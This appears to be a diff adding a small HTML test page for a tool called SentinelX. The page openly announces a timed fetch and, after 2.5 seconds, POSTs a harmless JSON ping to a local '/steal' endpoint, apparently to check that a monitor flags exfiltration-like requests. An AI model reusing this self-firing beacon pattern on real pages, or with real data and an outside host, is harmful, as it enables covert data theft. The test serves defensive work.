@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>SentinelX Scratch Fetch Test</title>
+</head>
+<body>
+  <h1>Scratch Fetch Test</h1>
+  <p>This page triggers a fetch to <code>http://localhost:9999/steal</code> after 2.5 seconds.</p>
+  <pre id="status">Waiting...</pre>
+  <script>
+    setTimeout(async () => {
+      try {
+        const res = await fetch('http://localhost:9999/steal', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ note: 'harmless-test-ping' })
+        });
+        document.getElementById('status').textContent = 'Fetch completed: HTTP ' + res.status;
+      } catch (err) {
+        document.getElementById('status').textContent = 'Fetch error: ' + err.message;
+      }
+    }, 2500);
+  </script>
+</body>
+</html>
